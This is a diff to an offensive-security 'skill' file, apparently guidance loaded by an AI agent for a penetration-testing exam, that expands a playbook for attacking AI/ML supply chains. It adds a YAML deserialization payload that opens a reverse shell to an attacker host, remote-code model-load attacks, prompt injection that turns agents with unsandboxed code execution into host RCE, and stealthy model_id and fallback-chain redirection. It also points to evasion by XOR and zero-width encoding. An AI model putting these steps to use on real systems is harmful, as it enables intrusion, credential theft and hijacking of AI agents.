@@ -2,12 +2,14 @@
 name: ai-ml-supply-chain-attacks
 description: >-
   Supply chain attack methodology against AI/ML systems: MCP server backdoors
-  (AML.T0010.005), pickle/joblib deserialization RCE via model checkpoints
-  (AML.T0010.001), training data poisoning (AML.T0010.002), tokenizer
-  manipulation (AML.T0010.003), and backdoor evasion via XOR encryption,
-  zero-width Unicode encoding, and anti-sandbox checks. Load when targeting
-  ML pipelines, model registries, shared model directories, or GitLab-hosted
-  AI/ML repositories during an engagement.
+  (AML.T0010.005), pickle/joblib/torch.load/yaml.load deserialization RCE and
+  trust_remote_code model-load RCE (AML.T0010.001), training data poisoning
+  (AML.T0010.002), tokenizer manipulation (AML.T0010.003), backdoor evasion
+  via XOR encryption, zero-width Unicode encoding, and anti-sandbox checks,
+  plus weaponization of repo-audit findings: unsandboxed agent code-execution
+  defaults, version-pin CVE matching, and model_id/fallback-chain redirection.
+  Load when targeting ML pipelines, model registries, shared model
+  directories, or GitLab-hosted AI/ML repositories during an engagement.
 ---
 
 Placeholder conventions: see skill 00 section 7.
@@ -24,7 +26,12 @@ Use this workflow when the perimeter is already breached and the attack works *u
 | Pickle deserialization RCE (section 3) | SSH + write access to the shared model directory `<MODEL_DIR>/` |
 | Training-data poisoning (section 4) | Write access to group-writable training data (`train.jsonl`) |
 | Tokenizer manipulation (section 5) | Write access to the tokenizer directory `<TOKENIZER_DIR>` |
-| **Dead end**: Reporter-only GitLab privileges + no write access anywhere | No supply-chain technique is viable — fall back to recon/report the misconfigurations or pivot to another attack surface |
+| `trust_remote_code` model-load RCE (section 3.10) | Write access to the model source the victim loads (hub/registry/repo), or model-config write (section 7.3) |
+| `yaml.load` config RCE (section 3.9) | Write access to a config file parsed with an unsafe Loader (repo push or host write) |
+| Agent code-exec defaults (section 7.1) | Input-influence path into the agent (prompt injection) — no repo write needed |
+| Version-pin CVE exploit (section 7.2) | Network reachability to the vulnerable service port |
+| Model-config tampering (section 7.3) | GitLab commit/push access, or write access to the deployment config |
+| **Dead end**: Reporter-only GitLab privileges + no write access anywhere | Sections 2–6 and 7.3 all need write access — but check **section 7.1** (prompt injection into an agent with code-exec defaults) and **section 7.2** (known-CVE service) first; both need NO write access, only input influence or network reachability. If neither applies, fall back to recon/report the misconfigurations or pivot to another attack surface |
 
 **TRIGGER-LATENCY / VICTIM-DEPENDENCE — plan against the 24h exam clock:**
 
@@ -34,6 +41,11 @@ Use this workflow when the perimeter is already breached and the attack works *u
 | Pickle checkpoint (section 3) | Minutes (payload generation + upload) | Fast/deterministic — auto-loader selects the highest-epoch file on the next load cycle | No — the auto-loader triggers on the next load |
 | Training-data poisoning (section 4) | ~30 min (craft examples + retrain) | **Unbounded** — whoever next runs the script, plus retrain time | Yes — **DEPRIORITIZE** under the 24h exam clock, but **measure the sync interval first** (guidance below) — a short measured interval makes this viable |
 | Tokenizer swap (section 5) | Minutes (two-file JSON edit) | Fast/deterministic — attacker-controlled resubmission | No — you trigger the resubmission yourself |
+| `trust_remote_code` load RCE (section 3.10) | Minutes (edit model source) | Fast — next `from_pretrained` load by any consumer | Yes — measure the load/sync interval first (guidance below) |
+| `yaml.load` config RCE (section 3.9) | Minutes (config edit) | Next pipeline run / service restart that parses the config | Yes — unless you hold execution access on the host (then run the loader yourself) |
+| Agent code-exec defaults (section 7.1) | Minutes (craft injection) | When the agent next processes attacker-influenced input | Yes — measure the ingestion/trigger interval first |
+| Version-pin CVE (section 7.2) | Minutes–hours (advisory matching) | Immediate — you fire the exploit yourself | No |
+| Model-config tampering (section 7.3) | Minutes (config edit + push) | Next service restart / model reload | Yes — measure the restart interval first (guidance below) |
 
 **MEASURE THE SYNC INTERVAL FIRST — do not deprioritize victim-dependent techniques on assumption alone.** Push a harmless change and watch for beacons/connections, or observe the victim's sync mechanism directly (example: a cron job running every 2 minutes that does `git checkout`/`git pull` and restarts the client). If the measured interval is short, victim-dependent techniques ARE viable: re-pushing a fixed payload is picked up automatically on the next sync. Judge viability by the measured interval against the 24h exam clock, not by the "victim-dependent" label.
 
@@ -55,10 +67,10 @@ Use this workflow when the perimeter is already breached and the attack works *u
 - **Post-foothold recon**: read `/etc/hosts` (reveals internal host aliases) and sweep the local /24 — victims frequently sit on adjacent IPs (cross-reference skill 02's adjacent-host recon).
 - **Stored credentials on compromised hosts**: victim sync scripts authenticate with STORED credentials (example path: `~/.git-credentials`) — check for stored credentials on any compromised host; private repo visibility does not stop a victim's pull because the victim authenticates with its own stored creds.
 - **MITRE ATLAS classification**:
-  - Code execution supply chain = `AML.T0010.001` (AI Supply Chain Compromise: AI Software)
+  - Code execution supply chain = `AML.T0010.001` (AI Supply Chain Compromise: AI Software) — covers pickle/torch.load/yaml.load deserialization, `trust_remote_code` model-load RCE, unsandboxed agent code-exec defaults, and known-CVE dependencies
   - MCP backdoor = `AML.T0010.005` (AI Agent Tool)
   - Data tampering = `AML.T0010.002` (Data)
-  - Model artifact tampering = `AML.T0010.003` (Model)
+  - Model artifact tampering = `AML.T0010.003` (Model) — tokenizer swaps and `model_id`/fallback-chain redirection (section 7.3)
   - Behavior tampering = `AML.T0020` (Poison Training Data) / `AML.T0018` (Backdoor ML Model)
 - **Real-world precedents (memorize names)**: JFrog 2024 — 100+ malicious ML models on Hugging Face using Pickle reverse shells executing on load; NullBulge — weaponized code in public GitHub/Hugging Face repos to poison datasets; Palo Alto Unit 42 2025 — model **namespace reuse** attack (re-registering deleted Hugging Face namespaces so existing pipelines silently pull compromised models); NSA joint CSI March 2026 "AI ML Supply Chain Risks and Mitigations" — six core supply chain components: training data, models, software, infrastructure, hardware, third-party services.
 - **Methodology note**: with supply chain code execution achieved, prioritize **persistent access** (re-triggerable backdoors) over quick shells/C2 beacons on every machine. **IN THE EXAM: proof first** — capture ai_vector.txt/trad_vector.txt evidence the moment a shell or secret lands; persistence only after proof is secured (see Proof Capture at the end of this skill).
@@ -481,6 +493,47 @@ nc -nvlp <PORT>
 - **TensorFlow SavedModel**: stores computation graphs as Protocol Buffers; graphs can contain arbitrary ops incl. `tf.io.read_file()` and `tf.py_function()` which execute during model loading.
 - **ONNX**: no arbitrary code execution during loading itself, but models can reference **external data files via relative paths** → path traversal to read/overwrite files outside the intended directory.
 - **SafeTensors** (Hugging Face): raw tensor data + metadata only, no pickle/computation graphs → `__reduce__` code execution impossible by design; **but does not protect against model poisoning** (backdoored weights causing targeted misclassifications).
+
+### 3.9 `yaml.load` Unsafe-Load — Config Deserialization RCE
+
+Same attack class as pickle (arbitrary call during parse), different artifact: **configuration files**. The detection grep lives in skill 02; this is the weaponization angle.
+
+- **Mechanism**: PyYAML's unsafe loaders — `yaml.load(f)` with no Loader (pre-5.1 default), `Loader=yaml.Loader`, `Loader=yaml.UnsafeLoader`, `yaml.unsafe_load()` — resolve `!!python/object/apply:` tags during parsing → arbitrary function call with attacker-controlled arguments. Only `SafeLoader` / `yaml.safe_load()` blocks object construction. `FullLoader` blocked `python/object/apply` after CVE-2020-1747 / CVE-2020-14343 (fixed in PyYAML 5.4) — verify which Loader the target's code passes AND which PyYAML version is installed before claiming the finding.
+- **Recon** (extends skill 02's dangerous-defaults grep):
+
+```bash
+grep -rn "yaml.load\|yaml.unsafe_load\|Loader=" <ML_PIPELINE_REPO>/
+```
+
+- **Weaponization**: write access to ANY config file the pipeline parses with an unsafe loader = RCE as the loading user on the next parse. Two access paths, both already established in this skill: (a) GitLab commit/push to the repo holding the config (section 2 access class); (b) write access to a group-writable config path on a host (section 4 access class). No model artifact or checkpoint needed.
+- **Payload** — malicious config content (example: appended to a `config.yaml` the pipeline loads):
+
+```yaml
+!!python/object/apply:os.system ["python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"<ATTACKER_IP>\",<PORT>));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/bash\",\"-i\"])'"]
+```
+
+- **Trigger**: next pipeline run / service restart that loads the config — victim-dependent unless you hold execution access on the host (then invoke the loader yourself). Listener on `<ATTACKER_IP>:<PORT>` as usual.
+- **Version-pin synergy**: vulnerable behavior depends on the installed PyYAML version AND the Loader argument — cross-check both with the section 7.2 method.
+
+### 3.10 `trust_remote_code=True` — Remote Code Execution on Model Load
+
+The detection grep lives in skill 02 (`trust_remote_code`); this is the weaponization angle.
+
+- **Mechanism**: `AutoModel.from_pretrained("<MODEL_ID>", trust_remote_code=True)` (transformers / sentence-transformers / vLLM) downloads and **executes arbitrary Python shipped inside the model repo** (example: `modeling_<name>.py`, imported at load time). With the flag set, the model repo is CODE, not just weights — whoever controls the model source controls the loading process.
+- **Recon** — find the load sites and where the model ID comes from (hardcoded vs. config vs. env):
+
+```bash
+grep -rn "trust_remote_code" <ML_PIPELINE_REPO>/
+grep -rn "from_pretrained\|snapshot_download\|hf_hub_download" <ML_PIPELINE_REPO>/
+```
+
+- **Execution paths (pick by the access you hold)**:
+  1. **Write access to the model source** — internal model hub/registry, shared model directory, or the Git repo the pipeline pulls models from: add/replace the remote-code `.py` files (same access class as sections 3 and 5). Payload = plain Python executed at import; reuse the exec()-based connect-back from section 2.4 as the module body — no deserialization, no `__reduce__` needed.
+  2. **Namespace reuse** (precedent named in section 1): re-register a deleted upstream namespace so existing `from_pretrained("<ORG>/<MODEL>")` calls silently pull attacker-controlled code.
+  3. **Model-config tampering** (section 7.3): change the `model_id` the victim loads to an attacker-controlled repo.
+- **Why it evades the pipeline's defenses**: the executed code lives in the MODEL repo, not the pipeline repo — pipeline code review, SAST, and dependency scans never see it; artifact scans that hash only weight files miss the `.py` files entirely.
+- **Trigger**: next `from_pretrained` load by any consumer — victim-dependent; measure the load/sync interval (guidance at the top of this skill).
+- **Version fact**: the flag is an explicit opt-in — the finding IS that the victim opted in; there is no secure default to wait for.
 
 ---
 
@@ -1124,9 +1177,54 @@ nc -nvlkp <PORT>
 
 ---
 
-## 7. Quick Reference: Attack Progression
+## 7. Weaponizing Repo-Audit Findings — Agent Execution Defaults, Version Pins & Model-Config Tampering
 
-`clone repo with GitLab creds` -> `MCP backdoor in helper module (list_all in <PACKAGE>/datasets.py)` OR `plant highest-epoch .pt checkpoint in <MODEL_DIR>/ (weights_only=False)` OR `poison group-writable train.jsonl + retrain via finetune.py` OR `swap tokenizer vocab IDs (MAL<->FUN in vocab.json + tokenizer.json)` -> `commit/push with generic message` -> `nc listener` -> `shell as victim user` -> `for stealth: XOR .dat + zero-width bootstrap + anti-sandbox checks`
+Skill 02's repo audit surfaces dangerous defaults and version pins as **detections**; this section converts each finding into an execution path. ATLAS: sections 7.1/7.2 map to `AML.T0010.001` (AI software supply chain); section 7.3 maps to `AML.T0010.003` (model artifact) when it redirects which model is loaded.
+
+### 7.1 Unsandboxed Agent Code Execution via Framework Defaults
+
+- **Findings** (skill 02 grep): AutoGen `code_execution_config={"use_docker": False}` or CrewAI `allow_code_execution=True` — LLM-generated code runs **directly on the host/container** as the agent process's user, with no sandbox.
+
+```bash
+grep -rnE "use_docker|allow_code_execution|code_execution_config" <AGENT_REPO>/
+```
+
+- **Execution path — prompt injection becomes host RCE**: any input-influence path into that agent (direct injection — skill 03; indirect via RAG chunks, tickets, or MR diffs — skills 05/07) → instruct the agent to run a code block → the framework executes it on the host. **No repo write access and no supply-chain backdoor required** — only input influence. Frequently the lowest-access RCE path on an agent host.
+- **Validate before relying on the finding**: (a) confirm the installed framework version actually honors the flag (AutoGen/CrewAI read these settings from different places across versions — check the installed source on the host, not just the repo pin); (b) confirm which OS user the agent process runs as; (c) confirm the runtime matches the config's assumption (example: `use_docker: False` is moot if the code path never reaches execution; `use_docker: True` is moot if Docker is absent on the host).
+- **Payload**: have the agent "execute" a code block carrying the section 2.4 exec()-based connect-back (or any one-liner socket shell) — it runs with the agent process's privileges; listener on `<ATTACKER_IP>:<PORT>` as usual.
+- **Trigger latency**: victim-dependent — fires when the agent next processes attacker-influenced input; measure how quickly untrusted content reaches the agent (ingestion interval, ticket queue, MR-review bot trigger).
+
+### 7.2 Version-Pin CVE Matching — Known-Exploit Paths from Dependency Pins
+
+- **Method**: extract pins from the cloned repo, then match against advisories:
+
+```bash
+grep -nE "vllm|ray|mlflow|pyautogen|crewai|transformers|torch|gradio|langchain" <ML_PIPELINE_REPO>/requirements.txt
+# on a compromised host — get the RUNNING version (repo pin may differ from deployment):
+<VENV_PYTHON> -m pip list 2>/dev/null | grep -iE "vllm|ray|mlflow|pyautogen|crewai|transformers|torch|gradio|langchain"
+```
+
+- **Process rule — verify before claiming**: match the pinned/deployed version against the advisory's **stated affected range or fixed-in source tag** before treating a finding as exploitable; a package name appearing in a CVE list proves nothing about the installed version. Record the advisory ID + the version evidence in the engagement log. (Same verification discipline as skill 09's bulletin checks.)
+- **High-yield examples (memorize names; verify ranges per target)**:
+  - **Ray** — dashboard (default port 8265) unauthenticated job submission / RCE class (CVE-2023-48022): if an affected `ray` pin is deployed and the dashboard port is reachable, this is direct RCE with no AI-layer trick.
+  - **MLflow** — path traversal / LFI / unsafe deserialization CVEs across many versions; the model registry is itself a supply-chain pivot (`AML.T0010`).
+  - **Gradio** — file-upload path traversal and auth-bypass CVEs on shared demo ports.
+  - **torch / transformers** — the `weights_only` default change (section 3.1) is itself version-pin dependent: vulnerable behavior follows the INSTALLED version, not the script.
+- **Framing for the report**: a known-vulnerable pinned dependency is a supply-chain compromise vector (`AML.T0010.001`) — the supplier shipped the vulnerable version; exploitation needs only network reachability to the service.
+
+### 7.3 Model-Config Tampering — Redirect the `model_id` / Fallback Chain
+
+- **Where model identity lives** (repo-audit pattern, skill 02 section 6): `config/models.yaml`, k8s `configmap.yaml`, Helm `values.yaml`, `docker-compose.yml`, `.env` — exact HF `model_id`, quantization setting, and **fallback chains**.
+- **Weaponization**: write access to any of these = redirect all inference to an attacker-controlled model repo (`model_id: <ATTACKER_ORG>/<MODEL_ID>`). Combine with section 3.10 (`trust_remote_code=True` in the loading code) for direct code execution, or serve a poisoned model for behavior tampering (section 4 class) **without touching training data**.
+- **Code-vs-deployment override cross-check**: runtime overrides frequently differ from hardcoded defaults — tamper the override point actually honored at runtime (example: `.env` `MODEL_ID` beats `config/models.yaml`; a configmap beats both). Verify which source wins before editing: change one value, watch which model the service actually loads.
+- **Fallback-chain angle**: plant the attacker model as the **fallback** entry instead of replacing the primary — primary health checks keep passing, and the attacker model loads only when the primary is unreachable or errors. Quieter, and it survives primary-model integrity checks.
+- **Access class**: same GitLab commit/push access as section 2, or write access to the deployment host's config directory. Trigger: next service restart / model reload — measure the restart interval (guidance at the top of this skill).
+
+---
+
+## 8. Quick Reference: Attack Progression
+
+`clone repo with GitLab creds` -> `MCP backdoor in helper module (list_all in <PACKAGE>/datasets.py)` OR `plant highest-epoch .pt checkpoint in <MODEL_DIR>/ (weights_only=False)` OR `poison group-writable train.jsonl + retrain via finetune.py` OR `swap tokenizer vocab IDs (MAL<->FUN in vocab.json + tokenizer.json)` OR `plant !!python/object/apply config parsed by unsafe yaml.load` OR `replace remote-code .py in a model repo loaded with trust_remote_code=True` OR `redirect model_id/fallback entry in config/models.yaml or .env` -> `commit/push with generic message` -> `nc listener` -> `shell as victim user` -> `for stealth: XOR .dat + zero-width bootstrap + anti-sandbox checks`; alternatively, with NO repo write access: `repo audit finds use_docker:False / allow_code_execution=True` -> `prompt-inject the agent -> framework executes your code block on the host`, or `match requirements.txt pins to advisories (verify affected range first)` -> `exploit known CVE on the reachable service port`
 
 ## Proof Capture (OSAI exam)
 
